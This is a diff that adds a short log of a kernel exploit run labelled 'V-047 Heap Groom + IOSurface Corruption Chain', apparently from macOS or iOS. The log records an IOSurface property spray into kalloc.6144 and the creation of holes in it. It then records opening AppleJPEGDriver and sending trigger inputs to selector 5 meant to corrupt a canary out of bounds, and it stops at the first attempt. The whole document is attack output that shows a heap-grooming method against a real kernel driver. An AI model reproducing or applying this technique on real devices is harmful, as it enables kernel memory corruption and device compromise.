@@ -1,0 +1,16 @@
+=== V-047 Heap Groom + IOSurface Corruption Chain ===
+PID=1115 UID=501
+
+[Step 1] Creating IOSurface for property spray...
+[+] IOSurface created: ID=14
+[Step 2] Spraying 512 properties (5120 bytes each) into kalloc.6144...
+[+] Spray complete: 512 objects in kalloc.6144
+[Step 3] Creating holes (deleting even-indexed properties 200-300)...
+[+] Created 50 holes in kalloc.6144
+[Step 4] Opening AppleJPEGDriver...
+[+] AppleJPEGDriver opened
+[Step 4b] Sending V-047 trigger inputs (sel 5, random prefix, CORRUPT! data)...
+          Each attempt may or may not OOB into our canary.
+          If kernel panics, last logged attempt is the trigger.
+
+attempt=0 sel=5 prefix=random data=CORRUPT!
